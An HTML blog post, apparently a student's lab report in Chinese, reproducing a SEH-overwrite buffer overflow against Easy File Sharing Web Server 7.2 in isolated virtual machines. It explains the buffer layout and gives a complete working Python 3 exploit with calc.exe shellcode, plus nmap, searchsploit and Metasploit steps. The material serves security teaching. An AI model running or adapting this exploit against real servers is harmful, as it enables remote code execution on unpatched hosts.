@@ -1,0 +1,671 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="Ye HuaiCong">
+
+
+
+
+
+<title>Easy File Sharing Web Server 7.2 远程溢出漏洞复现 | Hexo</title>
+
+
+
+    <link rel="icon" href="/%5Cdaomei-bear.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">YHC&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">YHC&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">Easy File Sharing Web Server 7.2 远程溢出漏洞复现</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">Ye HuaiCong</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">十二月 1, 2026&nbsp;&nbsp;22:00:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8/">信息安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <blockquote>
+<p><strong>作业要求</strong>：复现课件「漏洞测试模块」PPT 的全部内容；复现课本 P170 第 7.4 节的内容；主要步骤截图。</p>
+<p><strong>实验主线</strong>：环境准备 → 服务指纹识别 → 漏洞检索 → 投递利用 → 结果验证</p>
+<p><strong>声明</strong>：所有操作均在本地隔离的虚拟机实验环境中完成，靶机为自行搭建、专供学习使用的 Windows 虚拟机。文中技术仅用于安全学习与课程实验，请勿用于任何未授权的目标或网络。</p>
+</blockquote>
+<h2 id="一、实验环境"><a href="#一、实验环境" class="headerlink" title="一、实验环境"></a>一、实验环境</h2><table>
+<thead>
+<tr>
+<th align="left">角色</th>
+<th align="left">环境</th>
+<th align="left">说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">攻击机</td>
+<td align="left">Kali Linux（VMware）</td>
+<td align="left">自带 nmap、searchsploit、Python 3、msfconsole</td>
+</tr>
+<tr>
+<td align="left">靶机（实验一）</td>
+<td align="left">Windows 7 x64</td>
+<td align="left">安装 Easy File Sharing Web Server 7.2，端口 8000</td>
+</tr>
+<tr>
+<td align="left">靶机（实验二）</td>
+<td align="left">Windows 10</td>
+<td align="left">安装 Easy File Sharing Web Server 7.2，端口 80</td>
+</tr>
+<tr>
+<td align="left">网络</td>
+<td align="left">VMware 同一 VMnet（NAT 或仅主机）</td>
+<td align="left">两台虚拟机同网段、互相可达</td>
+</tr>
+</tbody></table>
+<p>靶机选用 Win7 &#x2F; Win10 而非更新的系统，是有原因的：本次用到的 EXP 依赖覆盖 SEH 链并跳转到栈上的 shellcode，而 Windows 7 默认 DEP 策略为 OptIn（只保护系统进程，不保护第三方程序）、SEHOP 默认也没有强制启用；Windows 8 以后 DEP 默认 AlwaysOn、SEHOP 默认开启，同一个 POC 更容易出现”服务崩溃但载荷不执行”的结果。</p>
+<p>靶机 IP 以 <code>ipconfig</code> 的输出为准：</p>
+<div class="image-box">
+                <img src="/images/ch5/image1.png" alt="靶机 ipconfig 输出，IPv4 为 192.168.235.131，网关 192.168.235.2" title="靶机 ipconfig 查看 IP" class="">
+                <p class="image-box-title">靶机 ipconfig 查看 IP</p>
+            </div>
+
+<p>网络这块只要保证两点：两台虚拟机在同一网段能互相 <code>ping</code> 通；靶机关闭防火墙（或放行对应端口）。Windows 默认不回应 ICMP，所以后面 nmap 一定要加 <code>-Pn</code>。</p>
+<h2 id="二、漏洞原理"><a href="#二、漏洞原理" class="headerlink" title="二、漏洞原理"></a>二、漏洞原理</h2><h3 id="2-1-漏洞成因"><a href="#2-1-漏洞成因" class="headerlink" title="2.1 漏洞成因"></a>2.1 漏洞成因</h3><p>Easy File Sharing Web Server（简称 EFS Web Server）是 Windows 下一款轻量的文件共享 &#x2F; 论坛型 Web 服务器，界面简单、开箱即用，也因此常被中小站点直接部署。它的 7.2 及之前版本存在多个远程缓冲区溢出漏洞，是入门 Windows 溢出利用的经典靶标。</p>
+<p>EFS 7.2 的 HTTP 服务在解析请求行（<code>GET</code> &#x2F; <code>HEAD</code> &#x2F; <code>POST</code>）时，把请求内容复制进<strong>固定长度的栈缓冲区却不做边界检查</strong>。攻击者提交超长请求后，栈上相邻的 SEH（Structured Exception Handling，结构化异常处理）记录被覆盖；异常发生时，系统从 SEH 链表中取出被篡改的处理函数指针并跳转执行，控制权就这样转移到了攻击者手里。</p>
+<h3 id="2-2-POC-缓冲区布局"><a href="#2-2-POC-缓冲区布局" class="headerlink" title="2.2 POC 缓冲区布局"></a>2.2 POC 缓冲区布局</h3><p>以 EDB-39009（<code>HEAD</code> 请求溢出）为例，POC 的缓冲区按固定布局构造：</p>
+<table>
+<thead>
+<tr>
+<th align="left">字段</th>
+<th align="left">值</th>
+<th align="left">作用</th>
+<th align="left">内存偏移</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">Junk</td>
+<td align="left"><code>A</code> × 4061</td>
+<td align="left">填充到 SEH 记录之前</td>
+<td align="left">0 ~ 4060</td>
+</tr>
+<tr>
+<td align="left">nSEH</td>
+<td align="left"><code>\xeb\x0a\x90\x90</code></td>
+<td align="left">短跳 0x0A，跳过 SEH 记录</td>
+<td align="left">4061 ~ 4064</td>
+</tr>
+<tr>
+<td align="left">SEH handler</td>
+<td align="left"><code>\x98\x97\x01\x10</code></td>
+<td align="left">改写为 <code>0x10019798</code> 处的 POP POP RET</td>
+<td align="left">4065 ~ 4068</td>
+</tr>
+<tr>
+<td align="left">NOP sled</td>
+<td align="left"><code>\x90</code> × 20</td>
+<td align="left">着陆缓冲区</td>
+<td align="left">4069 ~ 4088</td>
+</tr>
+<tr>
+<td align="left">Shellcode</td>
+<td align="left">101 字节</td>
+<td align="left">弹出 calc.exe，避开坏字符 <code>0x20</code> &#x2F; <code>0x2f</code> &#x2F; <code>0x5c</code></td>
+<td align="left">4089 起</td>
+</tr>
+<tr>
+<td align="left">尾部 NOP</td>
+<td align="left"><code>\x90</code> × 20</td>
+<td align="left">对齐</td>
+<td align="left">紧随其后</td>
+</tr>
+<tr>
+<td align="left">补齐</td>
+<td align="left"><code>A</code> × 290</td>
+<td align="left">让缓冲区总长达到 4500</td>
+<td align="left">至 4499</td>
+</tr>
+</tbody></table>
+<h3 id="2-3-触发顺序"><a href="#2-3-触发顺序" class="headerlink" title="2.3 触发顺序"></a>2.3 触发顺序</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">服务端发生访问违例 → 系统遍历 SEH 链 → 取出被改写的 handler 执行 POP POP RET</span><br><span class="line">→ 返回到 nSEH 的 EB 0A → 短跳 10 字节落入 NOP sled → 滑行至 shellcode → 弹出计算器</span><br></pre></td></tr></table></figure>
+
+<p>其中 <code>0x10019798</code> 是 EFS 自带模块里的 POP POP RET 地址，该模块没有启用 ASLR，所以偏移量和地址在不同 Windows 版本上基本通用——这也是这个 EXP 稳定可用的原因。</p>
+<h2 id="三、实验一：PPT-内容复现（searchsploit-Python-脚本）"><a href="#三、实验一：PPT-内容复现（searchsploit-Python-脚本）" class="headerlink" title="三、实验一：PPT 内容复现（searchsploit + Python 脚本）"></a>三、实验一：PPT 内容复现（searchsploit + Python 脚本）</h2><h3 id="3-1-部署靶标并启动服务"><a href="#3-1-部署靶标并启动服务" class="headerlink" title="3.1 部署靶标并启动服务"></a>3.1 部署靶标并启动服务</h3><p>在 Windows 靶机上安装 Easy File Sharing Web Server 7.2（安装包 <code>efssetup_20181.exe</code>），打开主界面进入 <strong>Options</strong>：</p>
+<ul>
+<li>把 <code>Port</code> 从 80 改成 <strong>8000</strong>，然后点旁边的 <strong>Restart</strong> 让配置生效；</li>
+<li>状态栏显示 <code>[Web Server is online]</code> 就说明服务起来了；</li>
+<li>顺手点 <code>Stop SSL</code> 关掉 443 端口，减少无关的暴露面。</li>
+</ul>
+<div class="image-box">
+                <img src="/images/ch5/image2.jpeg" alt="EFS 主界面 Options：Port 8000、URL http://192.168.235.131，状态栏 Web Server is online / SSL Server is offline" title="靶机服务配置：端口 8000，服务在线" class="">
+                <p class="image-box-title">靶机服务配置：端口 8000，服务在线</p>
+            </div>
+
+<p>建议这个时候在 VMware 里拍一个快照（比如命名 <code>EFS-clean</code>）。后面服务会被打崩很多次，有快照就能一键还原到干净状态，不用重装。</p>
+<h3 id="3-2-验证连通性"><a href="#3-2-验证连通性" class="headerlink" title="3.2 验证连通性"></a>3.2 验证连通性</h3><p>在 Kali 上读一下靶机的响应头：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -m 5 -I http://192.168.235.131:8000</span><br></pre></td></tr></table></figure>
+
+<p>返回 <code>HTTP/1.0 200 OK</code> 就说明链路是通的。</p>
+<div class="image-box">
+                <img src="/images/ch5/image3.png" alt="curl -I 读取响应头，返回 HTTP/1.0 200 OK，Server 字段为 Easy File Sharing Web Server" title="curl 读取响应头，确认服务在线" class="">
+                <p class="image-box-title">curl 读取响应头，确认服务在线</p>
+            </div>
+
+<p>这里有个容易疑惑的点：响应头里的 <code>Server: Easy File Sharing Web Server v6.9</code> 是这个软件<strong>写死的 banner 字符串</strong>，不随版本更新。实际装的版本是 7.2，两者并不矛盾——后面 nmap 扫出来也是 6.9，同理。</p>
+<h3 id="3-3-识别服务指纹"><a href="#3-3-识别服务指纹" class="headerlink" title="3.3 识别服务指纹"></a>3.3 识别服务指纹</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -Pn -p 8000 -sV 192.168.235.131</span><br></pre></td></tr></table></figure>
+
+<p><code>-Pn</code> 是必须的：Windows 默认不回 ICMP，nmap 的主机发现阶段会误判目标离线，直接跳过端口扫描。</p>
+<p>预期输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">8000/tcp open  http  Easy File Sharing Web Server httpd 6.9</span><br><span class="line">Service Info: OS: Windows</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image4.png" alt="nmap -Pn -p 8000 -sV 扫描结果：8000/tcp open http Easy File Sharing Web Server httpd 6.9，OS: Windows" title="nmap 服务识别结果" class="">
+                <p class="image-box-title">nmap 服务识别结果</p>
+            </div>
+
+<p>看到 <code>Easy File Sharing Web Server</code> 这一行，就完成了从”某台主机开着 8000 端口”到”运行着某个具体软件”的推断。<strong>版本信息就是攻击者的路标</strong>，这一步是整个漏洞测试的转折点。</p>
+<h3 id="3-4-检索漏洞库"><a href="#3-4-检索漏洞库" class="headerlink" title="3.4 检索漏洞库"></a>3.4 检索漏洞库</h3><p>Kali 自带 Exploit-DB 的本地镜像，用 <code>searchsploit</code> 检索：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">searchsploit easy file sharing</span><br></pre></td></tr></table></figure>
+
+<p>结果里和本次目标匹配的是这一条：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Easy File Sharing Web Server 7.2 - HEAD Request Buffer Overflow (SEH) | windows/remote/39009.py</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image5.png" alt="searchsploit easy file sharing 输出，包含 Web Server 7.2 - HEAD Request Buffer Overflow (SEH) windows/remote/39009.py 等多条记录" title="searchsploit 检索结果，39009.py 对应 HEAD 请求溢出" class="">
+                <p class="image-box-title">searchsploit 检索结果，39009.py 对应 HEAD 请求溢出</p>
+            </div>
+
+<p>同一页里还有 <code>39008.py</code>（GET 溢出）、<code>38829.py</code>（DEP Bypass + ROP）、<code>42256.rb</code>（POST 溢出的 Metasploit 模块）等一堆 7.2 的利用脚本——一个版本堆了十几个溢出漏洞，说明这个软件长期缺乏安全投入。这次选 <strong>39009</strong>：它是最直接的 SEH 覆盖利用，不需要额外绕过 DEP，和靶机的默认策略匹配。</p>
+<h3 id="3-5-分析利用脚本"><a href="#3-5-分析利用脚本" class="headerlink" title="3.5 分析利用脚本"></a>3.5 分析利用脚本</h3><p>脚本在 Kali 里的路径是 <code>/usr/share/exploitdb/exploits/windows/remote/39009.py</code>，也可以用 <code>searchsploit -x 39009</code> 直接看源码。</p>
+<p>填充长度、nSEH 与 SEH handler 的构造：</p>
+<div class="image-box">
+                <img src="/images/ch5/image6.png" alt="POC 源码片段：buff 由 4061 个 A 填充，nSEH 为 \xeb\x0A\x90\x90，SEH handler 为 \x98\x97\x01\x10" title="POC 源码：填充长度、nSEH 与 SEH handler" class="">
+                <p class="image-box-title">POC 源码：填充长度、nSEH 与 SEH handler</p>
+            </div>
+
+<p>NOP sled 与 shellcode 主体：</p>
+<div class="image-box">
+                <img src="/images/ch5/image7.png" alt="POC 源码片段：19 字节 NOP 后接 calc.exe shellcode，注释标明坏字符 \x20 \x2f \x5c" title="POC 源码：NOP sled 与 shellcode" class="">
+                <p class="image-box-title">POC 源码：NOP sled 与 shellcode</p>
+            </div>
+
+<p>补齐到 4500 字节并组装 <code>HEAD</code> 请求：</p>
+<div class="image-box">
+                <img src="/images/ch5/image8.png" alt="POC 源码片段：尾部 NOP 与 A 补齐到 4500 字节，最后 send 发送 HEAD + buff + HTTP/1.0 请求行" title="POC 源码：补齐到 4500 字节并组装 HEAD 请求" class="">
+                <p class="image-box-title">POC 源码：补齐到 4500 字节并组装 HEAD 请求</p>
+            </div>
+
+<h3 id="3-6-改写为-Python-3-并执行"><a href="#3-6-改写为-Python-3-并执行" class="headerlink" title="3.6 改写为 Python 3 并执行"></a>3.6 改写为 Python 3 并执行</h3><p>原脚本是 2015 年的 <strong>Python 2</strong> 代码，在新版 Kali 上直接跑会两处报错：一是 <code>print</code> 语句语法，二是 Python 3 的 <code>socket.send()</code> 要求传 <code>bytes</code>。改写时<strong>缓冲区构造完全不动</strong>，只调语法和字节串：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="keyword">import</span> socket, sys</span><br><span class="line"></span><br><span class="line">host = sys.argv[<span class="number">1</span>]</span><br><span class="line">port = <span class="built_in">int</span>(sys.argv[<span class="number">2</span>])</span><br><span class="line"></span><br><span class="line">shellcode = (</span><br><span class="line">    <span class="string">b&quot;\xd9\xcb\xbe\xb9\x23\x67\x31\xd9\x74\x24\xf4\x5a\x29\xc9&quot;</span></span><br><span class="line">    <span class="string">b&quot;\xb1\x13\x31\x72\x19\x83\xc2\x04\x03\x72\x15\x5b\xd6\x56&quot;</span></span><br><span class="line">    <span class="string">b&quot;\xe3\xc9\x71\xfa\x62\x81\xe2\x75\x82\x0b\xb3\xe1\xc0\xd9&quot;</span></span><br><span class="line">    <span class="string">b&quot;\x0b\x61\xa0\x11\xe7\x03\x41\x84\x7c\xdb\xd2\xa8\x9a\x97&quot;</span></span><br><span class="line">    <span class="string">b&quot;\xba\x68\x10\xfb\x5b\xe8\xad\x70\x7b\x28\xb3\x86\x08\x64&quot;</span></span><br><span class="line">    <span class="string">b&quot;\xac\x52\x0e\x8d\xdd\x2d\x3c\x3c\xa0\xfc\xbc\x82\x23\xa8&quot;</span></span><br><span class="line">    <span class="string">b&quot;\xd7\x94\x6e\x23\xd9\xe3\x05\xd4\x05\xf2\x1b\xe9\x09\x5a&quot;</span></span><br><span class="line">    <span class="string">b&quot;\x1c\x39\xbd&quot;</span>)</span><br><span class="line"></span><br><span class="line">buff  = <span class="string">b&quot;A&quot;</span> * <span class="number">4061</span></span><br><span class="line">buff += <span class="string">b&quot;\xeb\x0a\x90\x90&quot;</span></span><br><span class="line">buff += <span class="string">b&quot;\x98\x97\x01\x10&quot;</span></span><br><span class="line">buff += <span class="string">b&quot;\x90&quot;</span> * <span class="number">20</span></span><br><span class="line">buff += shellcode</span><br><span class="line">buff += <span class="string">b&quot;\x90&quot;</span> * <span class="number">20</span></span><br><span class="line">buff += <span class="string">b&quot;A&quot;</span> * (<span class="number">4500</span> - <span class="number">4061</span> - <span class="number">4</span> - <span class="number">4</span> - <span class="number">20</span> - <span class="built_in">len</span>(shellcode) - <span class="number">20</span>)</span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&quot;HEAD &quot;</span> + buff + <span class="string">b&quot; HTTP/1.0\r\n\r\n&quot;</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;Connecting to: %s:%d (payload %d bytes)&quot;</span> % (host, port, <span class="built_in">len</span>(payload)))</span><br><span class="line"></span><br><span class="line">s = socket.socket()</span><br><span class="line">s.settimeout(<span class="number">5</span>)</span><br><span class="line">s.connect((host, port))</span><br><span class="line">s.sendall(payload)</span><br><span class="line">s.close()</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;Done...&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>执行攻击：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 /tmp/efs_39009.py 192.168.235.131 8000</span><br></pre></td></tr></table></figure>
+
+<p>输出两行就说明发送完成。<code>4518</code> 这个数字是 4500 字节缓冲区加上 <code>HEAD </code> 和 <code> HTTP/1.0\r\n\r\n</code> 共 18 字节：</p>
+<div class="image-box">
+                <img src="/images/ch5/image9.png" alt="Kali 终端执行 python3 /tmp/efs_39009.py 192.168.235.131 8000，输出 Connecting to: 192.168.235.131:8000 (payload 4518 bytes) 与 Done..." title="Kali 侧执行 POC 并输出发送结果" class="">
+                <p class="image-box-title">Kali 侧执行 POC 并输出发送结果</p>
+            </div>
+
+<p>如果 Kali 里还装着 Python 2，也可以直接跑原版脚本：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python2 /usr/share/exploitdb/exploits/windows/remote/39009.py 192.168.235.131 8000</span><br></pre></td></tr></table></figure>
+
+<h3 id="3-7-判读结果"><a href="#3-7-判读结果" class="headerlink" title="3.7 判读结果"></a>3.7 判读结果</h3><p>发完立刻切到靶机桌面。如果<strong>弹出计算器</strong>，同时出现”Easy File Sharing Web Server 已停止工作”的系统对话框、EFS 主窗口消失，就说明利用成功了。</p>
+<div class="image-box">
+                <img src="/images/ch5/image10.png" alt="靶机桌面：弹出计算器窗口，同时出现 Easy File Sharing Web Server 已停止工作 对话框，背景仍是 Port 8000 的 EFS 界面" title="靶机弹出计算器并伴随程序停止工作提示" class="">
+                <p class="image-box-title">靶机弹出计算器并伴随程序停止工作提示</p>
+            </div>
+
+<p>这一张图同时给了三重证据：</p>
+<ul>
+<li>计算器 → shellcode 确实被执行了；</li>
+<li>“已停止工作”对话框 → <code>fsws.exe</code> 因异常终止；</li>
+<li>背景里还是配置好的 EFS 界面（Port 8000）→ 上下文对得上，不是别的窗口。</li>
+</ul>
+<h3 id="3-8-日志佐证"><a href="#3-8-日志佐证" class="headerlink" title="3.8 日志佐证"></a>3.8 日志佐证</h3><p>计算器只能证明载荷跑了，还不能证明执行流是被溢出劫持的。打开靶机的 <code>eventvwr</code> → Windows 日志 → 应用程序，找到时间吻合的 <strong>Application Error（事件 ID 1000）</strong> 记录：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">错误应用程序名称: fsws.exe，版本: 7.2.0.0</span><br><span class="line">错误模块名称: unknown，版本: 0.0.0.0</span><br><span class="line">异常代码: 0xc0000005</span><br><span class="line">异常偏移量: 0xffff0000</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image11.png" alt="事件查看器应用程序日志：事件 1000 Application Error，错误应用程序 fsws.exe，错误模块 unknown，异常代码 0xc0000005，异常偏移量 0xffff0000" title="事件 1000：错误模块 unknown，异常代码 0xc0000005" class="">
+                <p class="image-box-title">事件 1000：错误模块 unknown，异常代码 0xc0000005</p>
+            </div>
+
+<p><code>错误模块名称: unknown</code> 说明崩溃点不在任何已加载的 DLL 或 EXE 映像里，再配合 <code>0xffff0000</code> 这个非映像地址，正是<strong>执行流被跳转到栈上 shellcode 区域</strong>的典型特征。如果只是程序自身的普通缺陷，这里会显示 <code>ntdll.dll</code> 或 <code>fsws.exe</code>。</p>
+<h3 id="3-9-收尾"><a href="#3-9-收尾" class="headerlink" title="3.9 收尾"></a>3.9 收尾</h3><p>还原 <code>EFS-clean</code> 快照，让靶机回到实验前的干净状态；把临时的文件服务关掉；POC 留在 <code>/tmp</code> 就行。</p>
+<h2 id="四、实验二：课本-P170-第-7-4-节复现（Metasploit）"><a href="#四、实验二：课本-P170-第-7-4-节复现（Metasploit）" class="headerlink" title="四、实验二：课本 P170 第 7.4 节复现（Metasploit）"></a>四、实验二：课本 P170 第 7.4 节复现（Metasploit）</h2><h3 id="4-1-靶机环境"><a href="#4-1-靶机环境" class="headerlink" title="4.1 靶机环境"></a>4.1 靶机环境</h3><p>这条路径的靶机用 Windows 10，EFS Web Server 7.2 保持默认的 <strong>80 端口</strong>，正好和 Metasploit 模块的默认 <code>RPORT=80</code> 一致。</p>
+<div class="image-box">
+                <img src="/images/ch5/image12.png" alt="EFS 主界面 Options：Port 80、SSL Port 443，URL http://192.168.37.128，状态栏 Web Server is online / SSL Server is online" title="靶机 EFS 主界面：端口 80，服务在线" class="">
+                <p class="image-box-title">靶机 EFS 主界面：端口 80，服务在线</p>
+            </div>
+
+<p>浏览器访问 <code>http://&lt;靶机IP&gt;</code> 能看到 EFS 的 User Login 登录页，说明服务确实在对外提供 Web 服务：</p>
+<div class="image-box">
+                <img src="/images/ch5/image13.png" alt="浏览器访问 192.168.37.128，显示 Login - powered by Easy File Sharing Web Server 的 User Login 登录框" title="浏览器访问目标 Web 服务，出现登录页" class="">
+                <p class="image-box-title">浏览器访问目标 Web 服务，出现登录页</p>
+            </div>
+
+<h3 id="4-2-连通性与服务确认"><a href="#4-2-连通性与服务确认" class="headerlink" title="4.2 连通性与服务确认"></a>4.2 连通性与服务确认</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ping -c 2 192.168.37.128</span><br><span class="line">nmap -sV -Pn 192.168.37.128</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image14.png" alt="Kali 终端：ping 通 192.168.37.128，nmap -sV -Pn 结果显示 80/tcp open http Easy File Sharing Web Server httpd 6.9、443/tcp open ssl/https" title="ping 与 nmap -sV 扫描结果" class="">
+                <p class="image-box-title">ping 与 nmap -sV 扫描结果</p>
+            </div>
+
+<p>关键信息就是这两行：<code>80/tcp open http Easy File Sharing Web Server httpd 6.9</code> 和 <code>443/tcp open ssl/https Easy File Sharing Web Server SSL v6.9</code>。</p>
+<h3 id="4-3-启动-Metasploit"><a href="#4-3-启动-Metasploit" class="headerlink" title="4.3 启动 Metasploit"></a>4.3 启动 Metasploit</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfconsole</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch5/image15.png" alt="msfconsole 启动完成，显示 Metasploit 横幅与模块统计信息" title="启动 Metasploit Framework" class="">
+                <p class="image-box-title">启动 Metasploit Framework</p>
+            </div>
+
